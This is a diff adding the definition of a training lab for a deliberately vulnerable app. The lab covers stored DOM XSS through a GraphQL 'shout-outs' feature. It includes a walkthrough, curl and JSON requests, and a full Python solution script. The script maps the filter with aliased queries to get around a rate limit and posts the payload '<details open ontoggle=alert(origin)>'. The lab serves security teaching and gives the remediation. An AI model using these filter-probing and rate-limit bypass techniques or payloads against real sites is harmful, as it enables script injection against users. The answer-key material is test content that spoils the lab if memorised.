@@ -1,0 +1,272 @@
+id: graphql-lint-alias-oracle
+order: 73
+title: A one-bit lint, a rate limit and aliases
+category: graphql-api
+technique: dom
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: very-hard
+summary: Shout-outs are short notes with basic formatting, posted through GraphQL. Refusals say nothing, and checks are rate-limited.
+description: |
+  **Shout-outs** are short notes of thanks (up to 40 characters, basic formatting) shown on the **Shout-outs** page,
+  whose script draws the feed from the GraphQL API. A post that breaks the formatting rules is refused with
+  "Not allowed." and no reason; a separate check answers only true or false; both are limited to 20 requests a
+  minute.
+
+  Make script run when **Priya Shah** opens **Shout-outs** (`/shoutouts`).
+application:
+  feature: Shout-outs
+  route: /shoutouts
+  method: GraphQL query lintShoutout (aliased probes) → mutation postShoutout → GET /shoutouts (feed drawn by the page script)
+vulnerable_input:
+  source: GraphQL mutation postShoutout
+  name: text (a tag from the allowed list with an event-handler attribute the lint does not know)
+output_context: HTML written by the page script (innerHTML of each shout-out)
+sink: shoutoutText() in src/client/pages/shoutouts.js — target.innerHTML = text
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-184
+    name: Incomplete List of Disallowed Inputs
+  - id: CWE-799
+    name: Improper Control of Interaction Frequency
+learning_objectives:
+- Turn a one-bit answer into a map of what a filter allows.
+- Put many probes into one GraphQL request when requests are rate-limited.
+- Find the event a short element fires on its own, without a click.
+prerequisites:
+- Completed "Aliases past per-field moderation".
+- Completed "DOM XSS in the notification center".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views Shout-outs.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/shoutouts$
+  victim_steps:
+  - login: victim
+  - goto: /shoutouts
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-lint-alias-oracle). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "graphql-lint-alias-oracle", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/graphql/workspace.js
+  - services/app/src/client/pages/shoutouts.js
+  region: lab:graphql-lint-alias-oracle
+  vulnerable: The lint allows a list of tags and attributes and refuses the event-handler attributes on its own list; a handler missing from the list passes and the shout-out is stored as written. The page inserts each shout-out with innerHTML.
+  secure: A shout-out is accepted only if the rich-text sanitiser (no event handlers at all) leaves it unchanged, and the page sanitises it again with DOMPurify before inserting it.
+  secure_reference: services/app/src/graphql/workspace.js and services/app/src/client/pages/shoutouts.js (#region lab:graphql-lint-alias-oracle, secure branches)
+  data_flow:
+  - 'Oracle: query lintShoutout(text) → true or false; postShoutout answers "Not allowed." with no reason; 20 requests a minute per account'
+  - 'Probing: one request with an alias per probe (p0: lintShoutout(…) p1: lintShoutout(…) …) counts once'
+  - 'Source: mutation postShoutout(text: "<details open ontoggle=alert(origin)>") — details is an allowed tag, ontoggle is not on the refused list, 37 characters'
+  - 'Storage: shoutouts.text'
+  - 'Sink: /shoutouts loads { shoutouts { text … } } and writes each text with innerHTML; an open <details> fires toggle when it is inserted'
+  root_cause: |
+    The lint was a list of event handlers to refuse, and browsers keep adding events. A list of what is allowed
+    needs no list of what is not. The page trusted the lint instead of treating stored text as untrusted.
+  remediation: |
+    Allow attributes by name (and no event handlers at all), or sanitise with a maintained sanitiser and accept
+    only what it leaves unchanged. Sanitise again where the HTML is inserted. Count rate limits per operation or per
+    field, not per HTTP request.
+hints:
+- 'One request, many questions: GraphQL lets a query ask for the same field more than once under different names.'
+- Map the tags the lint allows, then the event handlers it refuses. Its list of refused handlers is not complete.
+- Some elements fire an event on their own as soon as they are inserted, if they start in the right state.
+solution:
+  payload: <details open ontoggle=alert(origin)>
+  walkthrough: |
+    1. (Requests below use an API key from **Developers** as `$KEY`; the GraphQL explorer at `/graphql` works too.) `postShoutout(text: "<b onclick=x>hi</b>")` answers `Not allowed.`;
+       `lintShoutout(text: "<b>hi</b>")` answers `true`. Both are limited to 20 requests a minute, so probing one
+       request at a time is slow.
+    2. **Aliases.** One request asks the lint about every tag at once; the limit counts the request, not the fields:
+       ```graphql
+       { p0: lintShoutout(text: "<a>x</a>") p1: lintShoutout(text: "<b>x</b>") p2: lintShoutout(text: "<details>x</details>") … }
+       ```
+       Allowed: `abbr b br cite code details em i kbd mark q s small strong sub summary sup time u`.
+    3. The same with an alias per event handler on `<b>`: most are refused, but `ontoggle` (and a few others the lint's
+       list does not know) pass.
+    4. A `<details>` element that starts `open` fires `toggle` when it is inserted, with no click. Post it (37
+       characters):
+       `request.json`:
+       ```json
+       {
+        "query": "mutation Post($text: String!) { postShoutout(text: $text) { id } }",
+        "variables": {
+         "text": "<details open ontoggle=alert(origin)>"
+        }
+       }
+       ```
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" --data @request.json
+       ```
+    5. Run the victim simulation: Priya's Shout-outs page writes the feed with `innerHTML` and the dialog opens.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A one-bit lint, a rate limit and aliases: solution script.
+
+    Shout-outs (40 characters) pass a lint of allowed tags and refused event handlers. postShoutout only says "Not
+    allowed.", lintShoutout answers one bit, and both are limited to 20 requests a minute. Aliases put a hundred probes
+    in one request: they find an allowed tag and an event handler missing from the lint's list."""
+    LAB = 'graphql-lint-alias-oracle'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    def gql(session, query, variables=None):
+        """POST one GraphQL request; returns the JSON answer ({data, errors})."""
+        body = {'query': query, **({'variables': variables} if variables else {})}
+        return session.json('POST', '/graphql', body)[2]
+
+
+    def fields_of(session, type_name):
+        """Introspection: the fields (or input fields) of a type, with descriptions."""
+        t = gql(session, '{ __type(name: "%s") { fields { name description } inputFields { name description } } }' % type_name)['data']['__type']
+        return {f['name']: f['description'] for f in (t['fields'] or t['inputFields'] or [])}
+
+    TAGS = ('a abbr b blockquote br button cite code details dialog div em font h1 i iframe img input kbd mark marquee '
+            'object p q s select small span strong sub summary sup svg table textarea time u video').split()
+    EVENTS = ('onabort onanimationend onanimationstart onauxclick onbeforeinput onbeforematch onbeforetoggle onbegin onblur '
+              'oncancel oncanplay onchange onclick onclose oncontentvisibilityautostatechange oncontextmenu oncopy oncut '
+              'ondblclick ondrag ondrop onend onerror onfocus onfocusin onfocusout ongotpointercapture oninput oninvalid '
+              'onkeydown onkeyup onload onlostpointercapture onmousedown onmouseenter onmouseleave onmousemove onmouseover '
+              'onpaste onpause onplay onpointerdown onpointerenter onpointerrawupdate onpointerup onprogress onreset onresize '
+              'onscroll onscrollend onscrollsnapchange onsearch onselect onselectionchange onselectstart onslotchange '
+              'onsubmit ontoggle ontouchstart ontransitionend onwebkitanimationend onwebkittransitionend onwheel').split()
+
+
+    def aliases(probes):
+        """One query with an alias per probe; answers {probe: bool}."""
+        query = '{ ' + ' '.join(f'p{i}: lintShoutout(text: {json.dumps(text)})' for i, text in enumerate(probes)) + ' }'
+        data = gql(alex, query)['data']
+        return {text: data[f'p{i}'] for i, text in enumerate(probes)}
+
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. postShoutout answers "Not allowed." without a reason; lintShoutout answers true or false.')
+    print('  ', gql(alex, 'mutation { postShoutout(text: "<b onclick=x>hi</b>") { id } }')['errors'][0]['message'])
+    print('   lint <b>hi</b>:', gql(alex, '{ lintShoutout(text: "<b>hi</b>") }')['data']['lintShoutout'])
+
+    step('2. One request with an alias per tag (requests are rate-limited, aliases are not).')
+    tags = [t for t, ok in aliases([f'<{t}>x</{t}>' for t in TAGS]).items() if ok]
+    print('   allowed tags:', ' '.join(re.match(r'<(\w+)', t).group(1) for t in tags))
+
+    step('3. One request with an alias per event handler, on an allowed tag.')
+    events = [re.search(r' (on\w+)=', t).group(1) for t, ok in aliases([f'<b {e}=x>x</b>' for e in EVENTS]).items() if ok]
+    print('   handlers the lint does not know:', ' '.join(events))
+
+    step('4. details is allowed and ontoggle is not refused: an open <details> fires toggle when it is inserted.')
+    payload = '<details open ontoggle=alert(origin)>'
+    print(f'   {payload} ({len(payload)} characters):', aliases([payload])[payload])
+    out = gql(alex, 'mutation Post($text: String!) { postShoutout(text: $text) { id } }', {'text': payload})
+    print('   posted shout-out', out['data']['postShoutout']['id'])
+
+    step('5. Priya opens Shout-outs.')
+    hits = run_victim()
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /shoutouts
+  - api:
+      method: POST
+      path: /graphql
+      json:
+        query: 'mutation Post($text: String!) { postShoutout(text: $text) { id } }'
+        variables:
+          text: <details open ontoggle=alert(origin)>
